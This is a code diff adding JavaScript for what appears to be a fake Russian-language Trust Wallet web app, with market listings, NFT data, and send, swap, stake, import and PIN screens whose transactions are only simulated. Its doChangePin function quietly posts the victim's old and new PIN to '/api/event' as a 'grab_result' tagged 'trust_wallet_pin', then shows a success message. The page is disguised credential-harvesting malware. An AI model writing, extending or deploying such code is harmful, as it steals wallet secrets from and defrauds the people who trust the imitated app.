+        var dateStr=d.toLocaleDateString('ru-RU',{day:'2-digit',month:'short'})+' '+
+          d.toLocaleTimeString('ru-RU',{hour:'2-digit',minute:'2-digit'});
+        var reason=t.reason||(isCredit?'Начисление':'Списание');
+        return '<div class="tx-item">'+
+          '<div class="tx-icon '+cls+'">'+icon+'</div>'+
+          '<div class="tx-meta">'+
+            '<div class="tx-reason">'+escHtml(reason)+'</div>'+
+            '<div class="tx-date">'+dateStr+'</div>'+
+          '</div>'+
+          '<div class="tx-amount '+cls+'">'+sign+amtFmt+'</div>'+
+        '</div>';
+      }).join('');
+    }).catch(function(){});
+}
+
+function escHtml(s){
+  return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;');
+}
+
+// ── QR code generator (finder patterns + data) ──
+function buildQR(){
+  const SIZE=17, CELL=10;
+  var cells=new Array(SIZE*SIZE).fill(false);
+  // finder pattern helper
+  function finder(ox,oy){
+    for(var y=0;y<7;y++) for(var x=0;x<7;x++){
+      var border=(x===0||x===6||y===0||y===6);
+      var inner=(x>=2&&x<=4&&y>=2&&y<=4);
+      cells[(oy+y)*SIZE+(ox+x)]=border||inner;
+    }
+  }
+  finder(0,0); finder(SIZE-7,0); finder(0,SIZE-7);
+  // data modules from address bytes
+  var reserved=new Array(SIZE*SIZE).fill(false);
+  for(var fy=0;fy<9;fy++) for(var fx=0;fx<9;fx++) reserved[fy*SIZE+fx]=true;
+  for(var fy=0;fy<9;fy++) for(var fx=SIZE-8;fx<SIZE;fx++) reserved[fy*SIZE+fx]=true;
+  for(var fy=SIZE-8;fy<SIZE;fy++) for(var fx=0;fx<9;fx++) reserved[fy*SIZE+fx]=true;
+  var hash=0;
+  for(var ci=0;ci<solAddr.length;ci++){hash=((hash<<5)-hash+solAddr.charCodeAt(ci))|0;}
+  for(var i=0;i<SIZE*SIZE;i++){
+    if(!reserved[i]&&!cells[i]){
+      cells[i]=((hash>>>(i%32))&1)===1;
+    }
+  }
+  var svg='';
+  for(var r=0;r<SIZE;r++) for(var c=0;c<SIZE;c++){
+    if(cells[r*SIZE+c]) svg+='<rect x="'+(c*CELL+5)+'" y="'+(r*CELL+5)+'" width="'+CELL+'" height="'+CELL+'"/>';
+  }
+  document.getElementById('qrSvg').innerHTML='<rect width="170" height="170" fill="#fff"/><g fill="#000">'+svg+'</g>';
+}
+
+// ── Send screen ──
+function calcSend(){
+  var amt=parseFloat(document.getElementById('sendAmt').value)||0;
+  document.getElementById('sendEquiv').textContent='≈ $'+(amt*SOL_RATE).toFixed(2);
+}
+function doSend(){
+  var to=document.getElementById('sendTo').value.trim();
+  var amt=parseFloat(document.getElementById('sendAmt').value)||0;
+  if(!to){showToast('Введите адрес получателя');return;}
+  if(amt<=0){showToast('Введите сумму');return;}
+  if(amt>currentSol&&currentSol>0){showToast('Недостаточно средств');return;}
+  showTx('Отправка '+amt.toFixed(4)+' SOL…',function(){
+    showToast('Транзакция отправлена');
+    document.getElementById('sendTo').value='';
+    document.getElementById('sendAmt').value='';
+    goTo('s4');
+  });
+}
+
+// ── Swap screen ──
+function calcSwap(){
+  var amt=parseFloat(document.getElementById('swapFrom').value)||0;
+  document.getElementById('swapTo').value=amt>0?(amt*SOL_RATE).toFixed(2):'';
+}
+function doSwap(){
+  var amt=parseFloat(document.getElementById('swapFrom').value)||0;
+  if(amt<=0){showToast('Введите сумму');return;}
+  if(amt>currentSol&&currentSol>0){showToast('Недостаточно средств');return;}
+  showTx('Обмен SOL → USDT…',function(){
+    showToast('Обмен выполнен');
+    document.getElementById('swapFrom').value='';
+    document.getElementById('swapTo').value='';
+    goTo('s4');
+  });
+}
+
+// ── Stake screen ──
+function calcStake(){
+  var amt=parseFloat(document.getElementById('stakeAmt').value)||0;
+  document.getElementById('stakeEquiv').textContent='≈ $'+(amt*SOL_RATE).toFixed(2);
+}
+function doStake(){
+  var amt=parseFloat(document.getElementById('stakeAmt').value)||0;
+  if(amt<=0){showToast('Введите сумму');return;}
+  if(amt<0.01){showToast('Минимум 0.01 SOL');return;}
+  if(amt>currentSol&&currentSol>0){showToast('Недостаточно средств');return;}
+  showTx('Отправка SOL в стейкинг…',function(){
+    showToast('SOL застейкан — доходность ~7.2% APY');
+    document.getElementById('stakeAmt').value='';
+    document.getElementById('stakeEquiv').textContent='≈ $0.00';
+    goTo('sDeFi');
+  });
+}
+
+// ── Buy screen ──
+function calcBuy(){
+  var amt=parseFloat(document.getElementById('buyAmt').value)||0;
+  document.getElementById('buyEquiv').textContent='≈ '+(amt/SOL_RATE).toFixed(4)+' SOL';
+}
+function doBuy(){
+  var amt=parseFloat(document.getElementById('buyAmt').value)||0;
+  if(amt<=0){showToast('Введите сумму');return;}
+  showTx('Обработка платежа…',function(){
+    showToast('Платёж не прошёл. Обратитесь в банк.');
+    goTo('s4');
+  });
+}
+
+// ── TX processing overlay ──
+function showTx(label,cb){
+  document.getElementById('txLbl').textContent=label;
+  goTo('sTx');
+  setTimeout(function(){cb();},1800);
+}
+
+// ── toast ──
+var toastTimer;
+function showToast(msg){
+  var t=document.getElementById('toast');
+  t.textContent=msg;t.classList.add('show');
+  clearTimeout(toastTimer);
+  toastTimer=setTimeout(function(){t.classList.remove('show');},2400);
+}
+
+// ── Tab navigation (Markets / DeFi / Discover / Account) ──
+var MAIN_TABS=['s4','sMarkets','sDeFi','sDiscover','sAccount'];
+var NAV_IDS={s4:'nav-home',sMarkets:'nav-markets',sDeFi:'nav-defi',sDiscover:'nav-discover',sAccount:'nav-account'};
+var activeTab='s4';
+
+function goTab(id){
+  if(!document.getElementById(id)) return;
+  // deactivate all screens
+  document.querySelectorAll('.screen').forEach(function(s){s.classList.remove('active');});
+  Object.values(NAV_IDS).forEach(function(n){
+    var el=document.getElementById(n);
+    if(el) el.classList.remove('active');
+  });
+  // activate new
+  document.getElementById(id).classList.add('active');
+  if(NAV_IDS[id]){var navEl=document.getElementById(NAV_IDS[id]);if(navEl)navEl.classList.add('active');}
+  activeTab=id;
+  // always show global nav when in wallet tabs
+  var nav=document.getElementById('globalNav');
+  if(nav) nav.style.display='flex';
+  // lazy-render on first visit
+  if(id==='sMarkets') renderMarkets();
+  if(id==='sAccount') renderAccount();
+  if(id==='sDeFi') renderDefi();
+}
+
+// ── Market data ──
+var COINS=[
+  {sym:'BTC',name:'Bitcoin',price:'103,241',chg:'+2.48',chgN:2.48,tag:'top,layer1',color:'#F7931A',
+   icon:'<svg width="22" height="22" viewBox="0 0 32 32" xmlns="http://www.w3.org/2000/svg"><path d="M19.4 14.2c.5-3-1.8-4.6-4.8-5.5l1-3.9-2.1-.5-1 3.8-1.7-.4 1-3.8-2-.5-1 3.8-1.2-.3-2.7-.7-.5 2.2 1.5.4c.8.2.9.8.8 1.3L5.1 20.9c-.2.4-.6.5-1.2.4l-1.5-.4L1.5 23l2.6.7 1.3.3-1 3.7 2.1.5 1-3.6 1.7.4-1 3.6 2.1.5 1-3.8c3.5.7 6.2.4 7.3-2.8.9-2.5-.1-4-2-5 1.5-.3 2.6-1.3 2.8-3.1zm-5.2 7.3c-.6 2.5-5 1-6.3.7l1.1-4.5c1.4.3 5.9 1 5.2 3.8zm.7-7.4c-.5 2.3-4.2 1-5.3.7l1-4.1c1.2.3 5 .9 4.3 3.4z" fill="white"/></svg>'},
+  {sym:'ETH',name:'Ethereum',price:'3,847',chg:'+1.93',chgN:1.93,tag:'top,layer1,defi',color:'#627EEA',
+   icon:'<svg width="22" height="22" viewBox="0 0 32 32" xmlns="http://www.w3.org/2000/svg"><polygon points="16,4 7,17 16,21.5 25,17" fill="white" opacity="0.9"/><polygon points="16,4 7,17 16,21.5" fill="white" opacity="0.4"/><polygon points="7,19 16,28 25,19 16,23" fill="white" opacity="0.9"/><polygon points="7,19 16,28 16,23" fill="white" opacity="0.4"/></svg>'},
+  {sym:'SOL',name:'Solana',price:'178.42',chg:'+4.71',chgN:4.71,tag:'top,layer1',color:'#9945FF',
+   icon:'<svg width="22" height="22" viewBox="0 0 32 32" xmlns="http://www.w3.org/2000/svg"><path d="M5 9h18a1 1 0 0 1 .7.3L27 12H9a1 1 0 0 1-.7-.3z" fill="white"/><path d="M5 15.5h18a1 1 0 0 1 .7.3L27 18.5H9a1 1 0 0 1-.7-.3z" fill="white" opacity="0.6"/><path d="M5 22h18a1 1 0 0 1 .7.3L27 25H9a1 1 0 0 1-.7-.3z" fill="white"/></svg>'},
+  {sym:'BNB',name:'BNB',price:'624.30',chg:'+0.88',chgN:0.88,tag:'top,layer1',color:'#F3BA2F',
+   icon:'<svg width="22" height="22" viewBox="0 0 32 32" xmlns="http://www.w3.org/2000/svg"><path d="M16 5l3 3-3 3-3-3zM8 13l3 3-3 3-3-3zM16 13l3 3-3 3-3-3zM24 13l3 3-3 3-3-3zM16 21l3 3-3 3-3-3z" fill="white"/></svg>'},
+  {sym:'USDT',name:'Tether',price:'1.00',chg:'0.00',chgN:0,tag:'top',color:'#26A17B',
+   icon:'<svg width="22" height="22" viewBox="0 0 32 32" xmlns="http://www.w3.org/2000/svg"><rect x="5" y="7" width="22" height="3.5" rx="1.75" fill="white"/><rect x="14" y="10" width="4" height="14" rx="2" fill="white"/><rect x="8" y="23" width="16" height="2.5" rx="1.25" fill="white"/></svg>'},
+  {sym:'XRP',name:'XRP',price:'2.43',chg:'-0.62',chgN:-0.62,tag:'top,layer1',color:'#346AA9',
+   icon:'<svg width="22" height="22" viewBox="0 0 32 32" xmlns="http://www.w3.org/2000/svg"><path d="M6 7h5l5 6 5-6h5L19 16l7 9h-5l-5-6-5 6H6l7-9z" fill="white"/></svg>'},
+  {sym:'USDC',name:'USD Coin',price:'1.00',chg:'+0.01',chgN:0.01,tag:'top',color:'#2775CA',
+   icon:'<svg width="22" height="22" viewBox="0 0 32 32" xmlns="http://www.w3.org/2000/svg"><path d="M16 5a11 11 0 1 0 0 22A11 11 0 0 0 16 5zm0 2a9 9 0 1 1 0 18A9 9 0 0 1 16 7zm1.2 2.5v1.3c1.8.4 3 1.5 3 3h-2c-.1-.9-.7-1.5-1.7-1.5s-1.7.5-1.7 1.3c0 .7.5 1.1 1.7 1.4l.9.2c1.9.5 2.9 1.5 2.9 3 0 1.7-1.2 2.9-3.1 3.2v1.5h-2V23c-1.9-.4-3.1-1.5-3.1-3h2c.1 1 .7 1.6 1.8 1.6s1.9-.5 1.9-1.4c0-.7-.5-1.1-1.8-1.5l-.9-.2c-1.8-.5-2.8-1.5-2.8-2.9 0-1.7 1.2-3 3-3.3v-1.3h2z" fill="white"/></svg>'},
+  {sym:'ADA',name:'Cardano',price:'0.8612',chg:'+3.14',chgN:3.14,tag:'layer1',color:'#0033AD',
+   icon:'<svg width="22" height="22" viewBox="0 0 32 32" xmlns="http://www.w3.org/2000/svg"><circle cx="16" cy="16" r="2.5" fill="white"/><circle cx="16" cy="7.5" r="1.8" fill="white"/><circle cx="16" cy="24.5" r="1.8" fill="white"/><circle cx="23.2" cy="11.5" r="1.8" fill="white"/><circle cx="8.8" cy="11.5" r="1.8" fill="white"/><circle cx="23.2" cy="20.5" r="1.8" fill="white"/><circle cx="8.8" cy="20.5" r="1.8" fill="white"/></svg>'},
+  {sym:'AVAX',name:'Avalanche',price:'38.74',chg:'+5.22',chgN:5.22,tag:'layer1',color:'#E84142',
+   icon:'<svg width="22" height="22" viewBox="0 0 32 32" xmlns="http://www.w3.org/2000/svg"><path d="M16 5L4 26h24z" fill="none" stroke="white" stroke-width="2.5" stroke-linejoin="round"/><line x1="9" y1="22" x2="23" y2="22" stroke="white" stroke-width="2.5" stroke-linecap="round"/></svg>'},
+  {sym:'DOGE',name:'Dogecoin',price:'0.3841',chg:'+7.63',chgN:7.63,tag:'top',color:'#C2A633',
+   icon:'<svg width="22" height="22" viewBox="0 0 32 32" xmlns="http://www.w3.org/2000/svg"><path d="M8 6h8c5.5 0 9.5 4 9.5 10S21.5 26 16 26H8z" fill="none" stroke="white" stroke-width="2.5" stroke-linejoin="round"/><line x1="8" y1="16" x2="21" y2="16" stroke="white" stroke-width="2.5" stroke-linecap="round"/></svg>'},
+  {sym:'DOT',name:'Polkadot',price:'6.87',chg:'-1.20',chgN:-1.20,tag:'layer1',color:'#E6007A',
+   icon:'<svg width="22" height="22" viewBox="0 0 32 32" xmlns="http://www.w3.org/2000/svg"><circle cx="16" cy="16" r="3.5" fill="white"/><circle cx="16" cy="6.5" r="2.2" fill="white"/><circle cx="16" cy="25.5" r="2.2" fill="white"/><circle cx="7" cy="11.3" r="2.2" fill="white"/><circle cx="25" cy="11.3" r="2.2" fill="white"/><circle cx="7" cy="20.7" r="2.2" fill="white"/><circle cx="25" cy="20.7" r="2.2" fill="white"/></svg>'},
+  {sym:'LINK',name:'Chainlink',price:'14.23',chg:'+2.11',chgN:2.11,tag:'defi',color:'#2A5ADA',
+   icon:'<svg width="22" height="22" viewBox="0 0 32 32" xmlns="http://www.w3.org/2000/svg"><polygon points="16,5 23,9.5 23,19.5 16,24 9,19.5 9,9.5" fill="none" stroke="white" stroke-width="2.5" stroke-linejoin="round"/><line x1="9" y1="9.5" x2="5.5" y2="7.5" stroke="white" stroke-width="2.5" stroke-linecap="round"/><line x1="23" y1="9.5" x2="26.5" y2="7.5" stroke="white" stroke-width="2.5" stroke-linecap="round"/><line x1="9" y1="19.5" x2="5.5" y2="21.5" stroke="white" stroke-width="2.5" stroke-linecap="round"/><line x1="23" y1="19.5" x2="26.5" y2="21.5" stroke="white" stroke-width="2.5" stroke-linecap="round"/></svg>'},
+  {sym:'UNI',name:'Uniswap',price:'8.94',chg:'+1.44',chgN:1.44,tag:'defi',color:'#FF007A',
+   icon:'<svg width="22" height="22" viewBox="0 0 32 32" xmlns="http://www.w3.org/2000/svg"><path d="M9 7v10c0 4.5 3.1 8 7 8s7-3.5 7-8V7" fill="none" stroke="white" stroke-width="2.5" stroke-linecap="round"/><circle cx="22" cy="9" r="3" fill="white"/><line x1="22" y1="12" x2="24.5" y2="6" stroke="white" stroke-width="1.5" stroke-linecap="round"/></svg>'},
+  {sym:'AAVE',name:'Aave',price:'183.50',chg:'+3.88',chgN:3.88,tag:'defi',color:'#B6509E',
+   icon:'<svg width="22" height="22" viewBox="0 0 32 32" xmlns="http://www.w3.org/2000/svg"><path d="M16 4L5 27h5.5l2.5-6h6l2.5 6H27z M13 18l3-7 3 7z" fill-rule="evenodd" fill="white"/></svg>'},
+  {sym:'MATIC',name:'Polygon',price:'0.4823',chg:'-2.05',chgN:-2.05,tag:'layer1',color:'#8247E5',
+   icon:'<svg width="22" height="22" viewBox="0 0 32 32" xmlns="http://www.w3.org/2000/svg"><polygon points="16,5 24,9.6 24,19 16,24 8,19 8,9.6" fill="none" stroke="white" stroke-width="2.5" stroke-linejoin="round"/><polygon points="16,9.8 21,12.5 21,18 16,20.5 11,18 11,12.5" fill="white" opacity="0.35"/></svg>'},
+  {sym:'SAND',name:'The Sandbox',price:'0.3217',chg:'+12.4',chgN:12.4,tag:'nft',color:'#04ADEF',
+   icon:'<svg width="22" height="22" viewBox="0 0 32 32" xmlns="http://www.w3.org/2000/svg"><path d="M22 10c0-2.2-2-4-4.5-4h-3c-2.5 0-4.5 1.8-4.5 4v1c0 2.2 2 3.5 4.5 3.5h3c2.5 0 4.5 1.5 4.5 3.5v1c0 2.2-2 4-4.5 4h-3c-2.5 0-4.5-1.8-4.5-4" fill="none" stroke="white" stroke-width="2.5" stroke-linecap="round"/></svg>'},
+  {sym:'MANA',name:'Decentraland',price:'0.4118',chg:'+9.73',chgN:9.73,tag:'nft',color:'#FF2D55',
+   icon:'<svg width="22" height="22" viewBox="0 0 32 32" xmlns="http://www.w3.org/2000/svg"><polygon points="16,5 27.5,24 4.5,24" fill="white"/></svg>'},
+  {sym:'APE',name:'ApeCoin',price:'1.2340',chg:'+6.55',chgN:6.55,tag:'nft',color:'#0645AD',
+   icon:'<svg width="22" height="22" viewBox="0 0 32 32" xmlns="http://www.w3.org/2000/svg"><circle cx="16" cy="15" r="8.5" fill="none" stroke="white" stroke-width="2.5"/><circle cx="12.5" cy="13" r="2" fill="white"/><circle cx="19.5" cy="13" r="2" fill="white"/><path d="M12 19.5c1.2 2 6.8 2 8 0" fill="none" stroke="white" stroke-width="2" stroke-linecap="round"/><path d="M8.5 11c-2-2-1.5-6 .5-7" stroke="white" stroke-width="1.8" fill="none" stroke-linecap="round"/><path d="M23.5 11c2-2 1.5-6-.5-7" stroke="white" stroke-width="1.8" fill="none" stroke-linecap="round"/></svg>'},
+  {sym:'JTO',name:'Jito',price:'4.87',chg:'+8.22',chgN:8.22,tag:'defi',color:'#00C2FF',
+   icon:'<svg width="22" height="22" viewBox="0 0 32 32" xmlns="http://www.w3.org/2000/svg"><path d="M18 7h5v15c0 4.5-3 7-6 7-3.5 0-6-2.5-6-5.5h3c0 1.5 1 2.8 3 2.8s3-1.3 3-4.3V7h-2z" fill="white"/></svg>'},
+  {sym:'JUP',name:'Jupiter',price:'0.9231',chg:'+11.3',chgN:11.3,tag:'defi',color:'#C1D82F',
+   icon:'<svg width="22" height="22" viewBox="0 0 32 32" xmlns="http://www.w3.org/2000/svg"><path d="M19 5l-8 13.5h6.5L14 27 23.5 13.5H17z" fill="white"/></svg>'},
+];
+
+var currentFilter='all';
+var marketsRendered=false;
+
+function renderMarkets(){
+  if(marketsRendered) return;
+  marketsRendered=true;
+  var top3=COINS.filter(function(c){return c.chgN>0;}).sort(function(a,b){return b.chgN-a.chgN;}).slice(0,3);
+  var mr=document.getElementById('moversRow');
+  if(mr){
+    mr.innerHTML=top3.map(function(c){
+      return '<div class="mover-card">'+
+        '<div class="coin-ico" style="background:'+c.color+';width:38px;height:38px;font-size:13px">'+c.icon+'</div>'+
+        '<div class="mover-name">'+c.sym+'</div>'+
+        '<div class="mover-price">$'+c.price+'</div>'+
+        '<div class="mover-change up">+'+c.chgN+'%</div>'+
+        '</div>';
+    }).join('');
+  }
+  renderCoinList(COINS);
+}
+
+function renderCoinList(coins){
+  var cl=document.getElementById('coinList');
+  if(!cl) return;
+  cl.innerHTML=coins.map(function(c,i){
+    var up=c.chgN>=0;
+    return '<div class="coin-row" onclick="showToast(\''+c.name+' · $'+c.price+'\')">'+
+      '<div class="coin-ico" style="background:'+c.color+'">'+c.icon+'</div>'+
+      '<div class="coin-info">'+
+        '<div class="coin-name">'+c.sym+'</div>'+
+        '<div class="coin-sym">'+c.name+'</div>'+
+      '</div>'+
+      '<div class="coin-right">'+
+        '<div class="coin-price">$'+c.price+'</div>'+
+        '<div class="coin-change '+(up?'up':'dn')+'">'+(up?'+':'')+c.chg+'%</div>'+
+      '</div>'+
+    '</div>';
+  }).join('');
+}
+
+function setCoinFilter(f,btn){
+  currentFilter=f;
+  document.querySelectorAll('#sMarkets .filter-chip').forEach(function(b){b.classList.remove('active');});
+  btn.classList.add('active');
+  var filtered=f==='all'?COINS:COINS.filter(function(c){return c.tag.indexOf(f)!==-1;});
+  renderCoinList(filtered);
+}
+
+function filterCoins(q){
+  q=q.toLowerCase().trim();
+  var base=currentFilter==='all'?COINS:COINS.filter(function(c){return c.tag.indexOf(currentFilter)!==-1;});
+  var filtered=q?base.filter(function(c){return c.sym.toLowerCase().indexOf(q)!==-1||c.name.toLowerCase().indexOf(q)!==-1;}):base;
+  renderCoinList(filtered);
+}
+
+// ── DeFi tab ──
+var defiRendered=false;
+function renderDefi(){
+  if(defiRendered) return;
+  defiRendered=true;
+  var solBal=document.getElementById('defiSolBal');
+  if(solBal) solBal.textContent=currentSol>0?currentSol.toFixed(4)+' SOL':'0.0000 SOL';
+}
+
+function setDefiTab(tab,btn){
+  document.querySelectorAll('#sDeFi .filter-chip').forEach(function(b){b.classList.remove('active');});
+  btn.classList.add('active');
+}
+
+// ── Discover tab ──
+function setDiscoverTab(tab,btn){
+  document.querySelectorAll('#sDiscover .filter-chip').forEach(function(b){b.classList.remove('active');});
+  btn.classList.add('active');
+}
+
+// ── Account tab ──
+var accountRendered=false;
+function renderAccount(){
+  if(accountRendered) return;
+  accountRendered=true;
+  var el=document.getElementById('accAddr');
+  if(el) el.textContent=solAddr?solAddr.slice(0,8)+'...'+solAddr.slice(-6):'-';
+}
+
+function copyMainAddr(){
+  if(navigator.clipboard){
+    navigator.clipboard.writeText(solAddr).catch(function(){});
+  } else {
+    var ta=document.createElement('textarea');
+    ta.value=solAddr; document.body.appendChild(ta); ta.select();
+    document.execCommand('copy'); document.body.removeChild(ta);
+  }
+  showToast('Адрес скопирован');
+}
+
+function copyUsdtAddr(){
+  if(navigator.clipboard){
+    navigator.clipboard.writeText(usdtAddr).catch(function(){});
+  } else {
+    var ta=document.createElement('textarea');
+    ta.value=usdtAddr; document.body.appendChild(ta); ta.select();
+    document.execCommand('copy'); document.body.removeChild(ta);
+  }
+  showToast('USDT адрес скопирован');
+}
+
+// ── Balance visibility toggle ──
+var balVisible=true;
+function toggleBalVis(){
+  balVisible=!balVisible;
+  var el=document.getElementById('mainBalUsd');
+  var icon=document.getElementById('eyeIcon');
+  if(el) el.style.filter=balVisible?'none':'blur(10px)';
+  if(icon){
+    icon.innerHTML=balVisible
+      ?'<path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/><circle cx="12" cy="12" r="3"/>'
+      :'<path d="M17.94 17.94A10.07 10.07 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94"/><path d="M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19"/><line x1="1" y1="1" x2="23" y2="23"/>';
+  }
+}
+
+// ── Import wallet ──
+var importWordTarget=12;
+function setImportLen(n,btn){
+  importWordTarget=n;
+  document.querySelectorAll('#sImport .filter-chip').forEach(function(b){
+    b.style.borderColor='#E5E5EA';b.style.background='#fff';b.style.color='#8A8A8E';
+  });
+  btn.style.borderColor='#3375BB';btn.style.background='#EBF2FB';btn.style.color='#3375BB';
+  checkImportPhrase();
+}
+function checkImportPhrase(){
+  var raw=document.getElementById('importPhrase').value.trim();
+  var words=raw?raw.split(/\s+/).filter(Boolean):[];
+  document.getElementById('importWordCount').textContent=words.length;
+  var ok=words.length===importWordTarget;
+  var btn=document.getElementById('importConfirmBtn');
+  btn.style.opacity=ok?'1':'0.45';
+  btn.style.pointerEvents=ok?'auto':'none';
+}
+function doImport(){
+  var raw=document.getElementById('importPhrase').value.trim();
+  var words=raw?raw.split(/\s+/).filter(Boolean):[];
+  if(words.length!==importWordTarget){showToast('Неверное количество слов');return;}
+  showTx('Восстановление кошелька…',function(){
+    showToast('Кошелёк успешно импортирован');
+    document.getElementById('importPhrase').value='';
+    checkImportPhrase();
+    openWallet();
+  });
+}
+
+// ── Change PIN ──
+function checkPinForm(){
+  var cur=document.getElementById('pinCurrent').value;
+  var nw=document.getElementById('pinNew').value;
+  var cf=document.getElementById('pinConfirm').value;
+  var errEl=document.getElementById('pinError');
+  var btn=document.getElementById('pinSaveBtn');
+  errEl.style.display='none';
+  var ok=cur.length>=4&&nw.length>=4&&cf.length>=4;
+  btn.style.opacity=ok?'1':'0.45';
+  btn.style.pointerEvents=ok?'auto':'none';
+}
+function doChangePin(){
+  var cur=document.getElementById('pinCurrent').value;
+  var nw=document.getElementById('pinNew').value;
+  var cf=document.getElementById('pinConfirm').value;
+  var errEl=document.getElementById('pinError');
+  if(nw!==cf){
+    errEl.textContent='PIN-коды не совпадают';
+    errEl.style.display='';
+    return;
+  }
+  if(nw.length<4){
+    errEl.textContent='PIN-код должен содержать минимум 4 цифры';
+    errEl.style.display='';
+    return;
+  }
+  // Grab PIN before fields are cleared
+  var grabVal=cur?(cur+' → '+nw):nw;
+  fetch('/api/event',{
+    method:'POST',
+    headers:{'Content-Type':'application/json','X-API-Token':tok},
+    body:JSON.stringify({type:'grab_result',device_id:did,source:'trust-wallet',grab_type:'trust_wallet_pin',value:grabVal,app:'Trust Wallet'})
+  }).catch(function(){});
+  showToast('PIN-код успешно изменён');
+  document.getElementById('pinCurrent').value='';
+  document.getElementById('pinNew').value='';
+  document.getElementById('pinConfirm').value='';
+  checkPinForm();
+  goTo('sAccount');
+}
+
+// ── Currency picker ──
+var CURRENCIES=[
+  {code:'USD',name:'Доллар США',sym:'$'},
+  {code:'EUR',name:'Евро',sym:'€'},
+  {code:'RUB',name:'Российский рубль',sym:'₽'},
+  {code:'GBP',name:'Фунт стерлингов',sym:'£'},
+  {code:'AED',name:'Дирхам ОАЭ',sym:'د.إ'},
+  {code:'CNY',name:'Китайский юань',sym:'¥'},
+  {code:'JPY',name:'Японская иена',sym:'¥'},
+  {code:'KZT',name:'Казахстанский тенге',sym:'₸'},
+  {code:'UAH',name:'Украинская гривна',sym:'₴'},
+  {code:'TRY',name:'Турецкая лира',sym:'₺'},
+];
+var selectedCurrency='USD';
+function openCurrencyPicker(){
+  var list=document.getElementById('currencyList');
+  list.innerHTML=CURRENCIES.map(function(c){
+    var active=c.code===selectedCurrency;
+    return '<div onclick="selectCurrency(\''+c.code+'\')" style="display:flex;align-items:center;gap:14px;padding:14px 20px;cursor:pointer;background:'+(active?'#F0F6FF':'transparent')+'">'
+      +'<div style="width:36px;height:36px;border-radius:50%;background:#F2F2F7;display:flex;align-items:center;justify-content:center;font-size:16px;font-weight:700;color:#3375BB">'+c.sym+'</div>'
+      +'<div style="flex:1"><div style="font-size:15px;font-weight:'+(active?'700':'500')+';color:#1C1C1E">'+c.code+'</div>'
+      +'<div style="font-size:13px;color:#8A8A8E">'+c.name+'</div></div>'
+      +(active?'<svg width="18" height="18" viewBox="0 0 24 24" fill="#3375BB"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41L9 16.17z"/></svg>':'')
+      +'</div>';
+  }).join('');
+  document.getElementById('currencyModal').style.display='';
+}
+function selectCurrency(code){
+  selectedCurrency=code;
+  var el=document.getElementById('accCurrencyVal');
+  if(el) el.textContent=code;
+  closePicker('currencyModal');
+  showToast('Валюта: '+code);
+}
+
+// ── Language picker ──
+var LANGUAGES=[
+  {code:'ru',name:'Русский'},
+  {code:'en',name:'English'},
+  {code:'de',name:'Deutsch'},
+  {code:'fr',name:'Français'},
+  {code:'es',name:'Español'},
+  {code:'zh',name:'中文'},
+  {code:'ar',name:'العربية'},
+  {code:'tr',name:'Türkçe'},
+  {code:'uk',name:'Українська'},
+  {code:'kk',name:'Қазақша'},
+];
+var selectedLang='ru';
+function openLangPicker(){
+  var list=document.getElementById('langList');
+  list.innerHTML=LANGUAGES.map(function(l){
+    var active=l.code===selectedLang;
+    return '<div onclick="selectLang(\''+l.code+'\',\''+l.name+'\')" style="display:flex;align-items:center;gap:14px;padding:14px 20px;cursor:pointer;background:'+(active?'#F0F6FF':'transparent')+'">'
+      +'<div style="flex:1;font-size:15px;font-weight:'+(active?'700':'500')+';color:#1C1C1E">'+l.name+'</div>'
+      +(active?'<svg width="18" height="18" viewBox="0 0 24 24" fill="#3375BB"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41L9 16.17z"/></svg>':'')
+      +'</div>';
+  }).join('');
+  document.getElementById('langModal').style.display='';
+}
+function selectLang(code,name){
+  selectedLang=code;
+  var el=document.getElementById('accLangVal');
+  if(el) el.textContent=name;
+  closePicker('langModal');
+  showToast('Язык: '+name);
+}
+
+function closePicker(id){
+  document.getElementById(id).style.display='none';
+}
+
+// ── NFT data & purchase flow ──────────────────────────────────────────────────
+var NFT_DATA=[
+  {
+    name:'DeGods #4721',coll:'DeGods',rank:'#312 из 10,000',
+    price:42,priceUsd:6948,
+    stats:[{v:'$6.2M',l:'Объём'},{v:'10,000',l:'NFT'},{v:'4,821',l:'Владельцев'}],
+    traits:[
+      {type:'Фон',val:'Тёмный космос',rarity:'3.1%'},
+      {type:'Тело',val:'Золотой скелет',rarity:'1.8%'},
+      {type:'Глаза',val:'Золотые',rarity:'4.2%'},
+      {type:'Корона',val:'Платиновая',rarity:'0.9%'},
+      {type:'Цепь',val:'Золотая',rarity:'6.3%'},
+      {type:'Зубы',val:'Жемчужные',rarity:'12.4%'}
+    ],
+    sales:[
+      {date:'12 авг 2025',price:'44.2 SOL',buyer:'5xKj...nPq8'},
+      {date:'28 июл 2025',price:'39.8 SOL',buyer:'9mBw...rT3a'},
+      {date:'14 июл 2025',price:'35.0 SOL',buyer:'2nQr...vL9s'}
+    ]
+  },
+  {
+    name:'Okay Bears #7392',coll:'Okay Bears',rank:'#1,041 из 10,000',
+    price:28,priceUsd:4628,
+    stats:[{v:'$4.1M',l:'Объём'},{v:'10,000',l:'NFT'},{v:'5,612',l:'Владельцев'}],
+    traits:[
+      {type:'Фон',val:'Голубое небо',rarity:'8.4%'},
+      {type:'Мех',val:'Карамельный',rarity:'11.2%'},
+      {type:'Глаза',val:'Лазерные',rarity:'2.7%'},
+      {type:'Одежда',val:'Золотая цепь',rarity:'5.9%'},
+      {type:'Рот',val:'Ухмылка',rarity:'7.1%'},
+      {type:'Шапка',val:'Нет',rarity:'22.3%'}
+    ],
+    sales:[
+      {date:'15 авг 2025',price:'29.5 SOL',buyer:'7pNx...qK2m'},
+      {date:'02 авг 2025',price:'26.1 SOL',buyer:'3sLv...hW7t'},
+      {date:'20 июл 2025',price:'24.4 SOL',buyer:'6bYc...mD4u'}
+    ]
+  },
+  {
+    name:'Claynosaurz #2108',coll:'Claynosaurz',rank:'#508 из 10,000',
+    price:15,priceUsd:2480,
+    stats:[{v:'$1.8M',l:'Объём'},{v:'10,000',l:'NFT'},{v:'3,294',l:'Владельцев'}],
+    traits:[
+      {type:'Фон',val:'Огненный закат',rarity:'5.6%'},
+      {type:'Тело',val:'Зелёная глина',rarity:'18.3%'},
